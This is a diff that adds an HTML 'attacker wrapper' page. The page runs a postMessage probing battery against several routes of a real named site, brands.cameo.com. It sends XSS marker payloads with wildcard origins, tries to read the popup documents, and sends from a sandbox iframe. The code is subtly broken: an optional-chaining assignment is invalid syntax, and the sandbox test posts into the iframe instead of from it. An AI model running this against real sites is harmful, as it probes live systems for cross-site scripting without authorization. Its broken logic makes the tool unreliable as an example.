@@ -1,0 +1,220 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta name="robots" content="noindex, nofollow">
+<meta charset="utf-8">
+<title>PostMessage Battery — Attacker Wrapper</title>
+<style>
+  body { font: 14px monospace; padding: 20px; background: #1a1a2e; color: #e0e0e0; }
+  #log { white-space: pre-wrap; word-break: break-all; background: #16213e; padding: 12px;
+         max-height: 60vh; overflow: auto; min-height: 200px; border: 1px solid #0f3460; }
+  button { margin: 4px; padding: 6px 14px; background: #0f3460; color: #e94560;
+           border: 1px solid #e94560; cursor: pointer; }
+  .result { color: #4ecca3; }
+  .fail { color: #e94560; }
+</style>
+</head>
+<body>
+<h1>PostMessage Battery — Attacker Wrapper</h1>
+<div>
+  <button id="btnTest" onclick="runBattery()">Run Battery</button>
+  <button id="btnReset" onclick="resetAll()">Reset</button>
+</div>
+<pre id="log">Ready. Click "Run Battery" to test postMessage across targets and origins.</pre>
+
+<!-- Sandbox iframe for null-origin sender tests -->
+<iframe id="sandbox" name="sandbox" sandbox="allow-scripts allow-popups"
+        style="display:none;" src="about:blank"></iframe>
+
+<script>
+const TARGETS = [
+  'https://brands.cameo.com/',
+  'https://brands.cameo.com/login',
+  'https://brands.cameo.com/signup',
+  'https://brands.cameo.com/search',
+  'https://brands.cameo.com/talent/davidortiz/book',
+  'https://brands.cameo.com/lists/zq',
+  'https://brands.cameo.com/unknown404'
+];
+
+const SAFE_PAYLOADS = [
+  { type: 'msg', data: 'ZQXSS_check', origin: 'trusted' },
+  { type: 'eval', data: "ZQXSS_"+document.domain, origin: 'eval-origin' },
+  { type: 'marker', data: { tag: 'img', src: 'zqMarker1', alt: "ZQXSS_"+document.domain } },
+  { type: 'popupPost', data: "postMessage('ZQXSS_"+document.domain+"','*')" }
+];
+
+let results = [];
+let msgId = 0;
+let globalReplies = [];
+
+// Listen for replies from all popups
+window.addEventListener('message', function(e) {
+  const data = typeof e.data === 'object' ? JSON.stringify(e.data) : String(e.data);
+  const src = (e.source ? (e.source === window ? 'this' : (e.source.document ? 'doc' : 'proxy')) : 'none');
+  const origin = e.origin || '(empty)';
+  log('RX origin=' + origin + ' source=' + src + ' data=' + data.substring(0,400), 'result');
+  globalReplies.push({ origin, data, src, ts: Date.now() });
+});
+
+function log(msg, cls) {
+  const el = document.getElementById('log');
+  const line = document.createElement('div');
+  line.className = cls || '';
+  line.textContent = '[t=' + new Date().toISOString().substr(11,8) + '] ' + msg;
+  el.appendChild(line);
+  el.scrollTop = el.scrollHeight;
+}
+
+function resetAll() {
+  results = [];
+  globalReplies = [];
+  document.getElementById('log').innerHTML = 'Reset. Ready.';
+}
+
+async function runBattery() {
+  log('=== Starting PostMessage Battery ===');
+  
+  for (let i = 0; i < TARGETS.length; i++) {
+    const route = TARGETS[i];
+    const payload = SAFE_PAYLOADS[i % SAFE_PAYLOADS.length];
+    
+    log('Opening popup: ' + route);
+    
+    try {
+      const popup = window.open(route, 'zqPopup' + i, 'width=800,height=600');
+      if (!popup || popup.closed) {
+        log('  Popup blocked or already closed for ' + route);
+        results.push({ route, status: 'blocked', detail: 'window.open returned null or closed' });
+        continue;
+      }
+      
+      // Wait for popup to settle
+      await new Promise(resolve => setTimeout(resolve, 3000));
+      
+      const proxyAlive = !popup.closed;
+      log('  Route ' + route + ' proxy alive: ' + proxyAlive);
+      
+      if (proxyAlive) {
+        msgId = i * 10 + 1;
+        
+        // Send postMessage immediately (pre-commit)
+        try {
+          popup.postMessage(JSON.stringify({ 
+            type: 'battery', 
+            msgId: msgId,
+            payload: payload,
+            from: 'https://' + window.location.host 
+          }), '*');
+          log('  Sent immediate postMessage to ' + route + ' (msgId=' + msgId + ')');
+          results[results.length - 1]?.postStatus = 'immediate_sent';
+        } catch (pe) {
+          log('  Immediate postMessage failed: ' + pe.message);
+          results.push({ route, status: 'post_failed', detail: pe.message });
+          popup.close();
+          continue;
+        }
+        
+        // Send same-origin specific (targetOrigin = brands.cameo.com)
+        try {
+          popup.postMessage(JSON.stringify({ type: 'same-origin', msgId: msgId+10 }), 'https://brands.cameo.com');
+          log('  Sent same-origin postMessage to ' + route);
+        } catch (pe2) {
+          log('  Same-origin postMessage note: ' + pe2.message);
+        }
+        
+        // Interval battery sends (2 seconds apart for timeout headless)
+        for (let j = 0; j < 5; j++) {
+          await new Promise(r => setTimeout(r, 2000));
+          msgId = i * 10 + j + 2;
+          const repeatPayload = JSON.stringify({ 
+            type: 'repeat', 
+            data: 'ZQXSS_repeat_' + (i*10+j+2),
+            from: 'battery-' + i,
+            intervalMs: j * 2000
+          });
+          try {
+            popup.postMessage(repeatPayload, '*');
+            log('  Battery send ' + (j+1) + '/5 to ' + route + ' (msgId=' + msgId + ')');
+          } catch(pe3) {
+            log('  Battery send ' + (j+1) + ' failed for ' + route + ': ' + pe3.message);
+          }
+        }
+        
+        // Try to read popup document
+        let docRead = false;
+        let docTitle = '(none)';
+        try {
+          const popupDoc = popup.document || popup.contentDocument;
+          if (popupDoc) {
+            docRead = true;
+            docTitle = popupDoc.title || '(no title)';
+            log('  Popup document.title: ' + docTitle);
+          }
+        } catch (docErr) {
+          log('  Cannot read popup document: ' + docErr.message);
+        }
+        
+        // Final send (post-settle)
+        await new Promise(r => setTimeout(r, 1000));
+        try {
+          popup.postMessage(JSON.stringify({ type: 'final', data: "ZQXSS_final_" + document.domain }), '*');
+          log('  Final postMessage to ' + route);
+        } catch(pe4) {
+          log('  Final postMessage note: ' + pe4.message);
+        }
+        
+        popup.close();
+        results.push({ route, status: 'ok', proxyAlive, docRead, docTitle, msgId: msgId });
+      } else {
+        log('  Popup for ' + route + ' was closed (COOP may have severed).');
+        results.push({ route, status: 'coop_severed', detail: 'popup.closed=true immediately' });
+      }
+    } catch (outerErr) {
+      log('  Outer error for ' + route + ': ' + outerErr.message);
+      results.push({ route, status: 'error', detail: outerErr.message });
+    }
+  }
+  
+  log('=== Battery complete. ' + results.length + ' routes tested ===');
+  log('Replies captured: ' + globalReplies.length);
+  if (globalReplies.length > 0) {
+    for (let r = 0; r < globalReplies.length; r++) {
+      log('  Reply #' + (r+1) + ': origin=' + globalReplies[r].origin + ' data=' + globalReplies[r].data.substring(0,200));
+    }
+  }
+  
+  // Test 2: Sandbox iframe (null origin sender)
+  log('--- Starting Sandbox (null-origin) battery ---');
+  try {
+    const sb = document.getElementById('sandbox');
+    // Set sandbox src to a blank page so it has origin=null
+    sb.src = 'about:blank';
+    await new Promise(r => setTimeout(r, 1500));
+    
+    const sbWin = sb.contentWindow;
+    if (sbWin) {
+      for (let i = 0; i < Math.min(TARGETS.length, 4); i++) {
+        const payload = SAFE_PAYLOADS[i % SAFE_PAYLOADS.length];
+        msgId = 200 + i;
+        try {
+          sbWin.postMessage(JSON.stringify({ type: 'sandbox', msgId, payload, from: 'null-iframe' }), TARGETS[i]);
+          log('  Sandbox (origin=null) sent to ' + TARGETS[i] + ' (msgId=' + msgId + ')');
+        } catch (sbErr) {
+          log('  Sandbox postMessage to ' + TARGETS[i] + ': ' + sbErr.message);
+        }
+      }
+      
+      // Wait for replies from sandbox sends
+      await new Promise(r => setTimeout(r, 4000));
+      log('  Sandbox battery complete. Total replies: ' + globalReplies.length);
+    }
+  } catch (sbOuter) {
+    log('  Sandbox outer error: ' + sbOuter.message);
+  }
+  
+  log('=== All tests complete ===');
+}
+</script>
+</body>
+</html>
